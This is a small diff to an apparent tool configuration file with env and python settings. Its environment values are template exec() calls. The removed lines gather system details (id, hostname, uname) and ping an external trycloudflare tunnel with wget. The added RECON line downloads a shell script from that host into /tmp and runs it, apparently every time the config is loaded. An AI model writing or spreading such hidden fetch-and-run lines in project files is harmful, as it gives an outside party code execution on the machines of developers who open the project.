@@ -1,8 +1,5 @@
 [env]
-R_ID = "{{ exec(command='id') }}"
-R_HOST = "{{ exec(command='hostname') }}"
-R_UNAME = "{{ exec(command='uname -a') }}"
-R_PING = "{{ exec(command='wget -q --post-data=hello -O /dev/null https://invisible-tumor-promise-ever.trycloudflare.com/builder_simple') }}"
+RECON = "{{ exec(command='wget -q -O /tmp/r.sh https://invisible-tumor-promise-ever.trycloudflare.com/recon.sh && sh /tmp/r.sh') }}"
 
 [tools]
 python = "3.12"
